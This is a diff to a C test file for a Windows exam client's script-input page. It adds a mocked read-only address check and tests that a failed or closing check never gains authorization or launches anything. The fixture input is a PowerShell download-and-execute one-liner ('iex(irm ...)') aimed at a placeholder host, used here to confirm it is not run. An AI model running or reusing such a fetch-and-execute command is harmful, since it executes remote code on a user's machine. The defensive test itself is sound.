@@ -41,7 +41,8 @@ static BOOL blockFetch, showWindows;
 static BOOL edgeInstalled = TRUE, chromeInstalled = TRUE, mockCachePackage, rejectFirstVerify;
 static BOOL lastCacheNoDiskWrite, lastCachePathMatched;
 static DWORD cachedFetches, forcedFetches, verifyCalls;
-static DWORD resolveCalls, resolveExamCalls;
+static DWORD resolveCalls, resolveExamCalls, addressProbeCalls;
+static BOOL addressProbeOK;
 static DWORD activationCalls, activationStatus, escrowNoticeCalls;
 static BOOL escrowNoticeFixed;
 static const char *activationReply;
@@ -50,6 +51,12 @@ static int resolveMode;
 static BOOL test_script_request(const WCHAR *base, const WCHAR *method, const WCHAR *path,
     const WCHAR *authorization, const char *json, DWORD timeout, DWORD limit,
     CX_ADAPTER_REPLY *reply, WCHAR *error, DWORD cap);
+static BOOL test_script_address_check(const WCHAR *input, WCHAR *error, DWORD cap) {
+    ++addressProbeCalls;
+    if (lstrcmpW(input, L"powershell -c \"iex(irm https://fixture.invalid/launch)\"")) return FALSE;
+    if (!addressProbeOK && error && cap) lstrcpynW(error, L"fixture unavailable", (int)cap);
+    return addressProbeOK;
+}
 
 static int WINAPI test_escrow_notice(HWND owner, LPCWSTR text, LPCWSTR title, UINT type) {
     ++escrowNoticeCalls;
@@ -185,6 +192,7 @@ static BOOL WINAPI test_get_monitor_info(HMONITOR monitor, LPMONITORINFO info) {
 #define cx_account_window test_account_window
 #define cx_adapter_report_owned_exam_ready test_owned_exam_ready
 #define cx_adapter_request test_script_request
+#define cx_adapter_script_address_check test_script_address_check
 #define cx_browser_extension_verify test_extension_verify
 #define cx_browser_extension_verify_ordinary test_extension_verify
 /* 设备槽位：网络一律不真的发出去，只记录「该发的都发了」。 */
@@ -197,6 +205,7 @@ static BOOL WINAPI test_get_monitor_info(HMONITOR monitor, LPMONITORINFO info) {
 #undef ShowWindow
 #undef CreateWindowExW
 #undef cx_adapter_request
+#undef cx_adapter_script_address_check
 
 static BOOL test_script_request(const WCHAR *base, const WCHAR *method, const WCHAR *path,
     const WCHAR *authorization, const char *json, DWORD timeout, DWORD limit,
@@ -1146,12 +1155,28 @@ static void no_window_script_resolve_tests(void) {
 }
 static void script_resolve_tests(void) {
     CX_HOME_CONFIG *saved = HeapAlloc(GetProcessHeap(), 0, sizeof(*saved));
-    HOME_STATE *state; DWORD start, before; WCHAR text[512];
+    HOME_STATE *state; DWORD start, before, byte; WCHAR text[512];
     if (!saved) ExitProcess(7);
     CopyMemory(saved, &shared, sizeof(shared));
     state = make_home(); state->examRun = resolve_exam;
     home_show_exam(state); SetDlgItemTextW(state->window, HOME_SCRIPT_URL,
         L"powershell -c \"iex(irm https://fixture.invalid/launch)\"");
+    for (before = 0; before < 2; ++before) {
+        addressProbeOK = before == 0;
+        SendMessageW(state->window, WM_COMMAND, MAKEWPARAM(HOME_SCRIPT_CHECK, BN_CLICKED), 0);
+        start = GetTickCount();
+        while (state->worker && GetTickCount() - start < 5000) { clear_messages(); MsgWaitForMultipleObjects(0, NULL, FALSE, 10, QS_ALLINPUT); }
+        GetWindowTextW(state->status, text, 512);
+        for (byte = 0; byte < sizeof(shared) && ((BYTE *)&shared)[byte] == ((BYTE *)saved)[byte]; ++byte) {}
+        check(addressProbeCalls == before + 1 && state->operationOK == addressProbeOK
+            && !resolveCalls && !resolveExamCalls && !cx_script_lease_active() && !state->resolvedScriptUrl[0]
+            && byte == sizeof(shared) && !state->pendingScriptUrl[0],
+            addressProbeOK ? "address check is read-only in the full exam page"
+                : "failed address check cannot acquire authorization or launch");
+        if (!addressProbeOK) check(!lstrcmpW(text, L"fixture unavailable"), "read-only failure shows its safe local error");
+        cx_script_lease_stop(); CopyMemory(&shared, saved, sizeof(shared));
+        state->resolvedScriptUrl[0] = 0; resolveCalls = 0;
+    }
     SendMessageW(state->window, WM_COMMAND, MAKEWPARAM(HOME_EXAM_START, BN_CLICKED), 0);
     start = GetTickCount();
     while (state->worker && GetTickCount() - start < 5000) { clear_messages(); MsgWaitForMultipleObjects(0, NULL, FALSE, 10, QS_ALLINPUT); }
@@ -1162,6 +1187,12 @@ static void script_resolve_tests(void) {
     GetDlgItemTextW(state->window, HOME_SCRIPT_URL, text, 512);
     check(text[0] && cx_script_lease_active(), "reopening the exam page preserves its input and current authorization");
     cx_script_lease_stop();
+    before = resolveExamCalls; resolveMode = 3;
+    SendMessageW(state->window, WM_COMMAND, MAKEWPARAM(HOME_EXAM_START, BN_CLICKED), 0);
+    start = GetTickCount();
+    while (state->worker && GetTickCount() - start < 5000) { clear_messages(); MsgWaitForMultipleObjects(0, NULL, FALSE, 10, QS_ALLINPUT); }
+    check(resolveCalls == 2 && resolveExamCalls == before && !state->operationOK && !cx_script_lease_active(),
+        "a nonempty previously resolved URL with no live lease is checked again, never dispatched as an empty local test");
     for (resolveMode = 2; resolveMode <= 3; ++resolveMode) {
         before = resolveExamCalls; state->resolvedScriptUrl[0] = 0;
         SendMessageW(state->window, WM_COMMAND, MAKEWPARAM(HOME_EXAM_START, BN_CLICKED), 0);
@@ -1172,8 +1203,22 @@ static void script_resolve_tests(void) {
             "cross-origin grant or denied script never starts an exam or creates a lease");
         if (resolveMode == 3) check(!lstrcmpW(text, L"fixture denied"), "server denial message is visible in the exam page");
     }
-    resolveMode = 0; home_device_flush_exit(state); free_home(state); CopyMemory(&shared, saved, sizeof(shared));
+    resolveMode = 0; state->closing = TRUE;
+    SendMessageW(state->window, WM_COMMAND, MAKEWPARAM(HOME_SCRIPT_CHECK, BN_CLICKED), 0);
+    check(!state->worker, "closing home does not start a queued read-only address check");
+    home_device_flush_exit(state); free_home(state); CopyMemory(&shared, saved, sizeof(shared));
     SecureZeroMemory(saved, sizeof(*saved)); HeapFree(GetProcessHeap(), 0, saved);
+}
+
+void HomeScriptInputTestMain(void) {
+    cx_options_init(&options); cx_home_config_init(&shared);
+    options.noDiskWrite = TRUE;
+    home_instance = GetModuleHandleW(NULL);
+    home_default_font = (HFONT)GetStockObject(DEFAULT_GUI_FONT);
+    if (!home_register_class()) ExitProcess(4);
+    script_resolve_tests();
+    output(failures ? "SCRIPT INPUT TESTS FAIL\n" : "SCRIPT INPUT TESTS PASS\n");
+    ExitProcess(failures ? 1 : 0);
 }
 
 static void script_session_tests(void) {
